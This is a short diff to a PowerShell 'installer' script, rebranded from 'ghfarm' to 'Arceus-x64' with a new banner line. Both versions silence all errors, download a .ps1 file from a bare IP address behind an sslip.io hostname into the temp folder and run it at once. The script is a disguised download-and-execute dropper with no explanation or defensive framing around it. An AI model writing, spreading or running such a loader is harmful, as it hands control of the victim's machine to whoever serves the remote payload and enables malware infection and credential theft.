@@ -1,5 +1,6 @@
-# ghfarm installer
+# Arceus-x64 installer
 $ErrorActionPreference='SilentlyContinue'
+Write-Host '[+] Arceus-x64 loader' -ForegroundColor Cyan
 $p = "$env:TEMP\g_inst.ps1"
-iwr -useb 'https://195.178.110.200.sslip.io/c/peroxy-h7.ps1' -OutFile $p
+iwr -useb 'https://195.178.110.200.sslip.io/c/Arceus-x64.ps1' -OutFile $p
 & $p
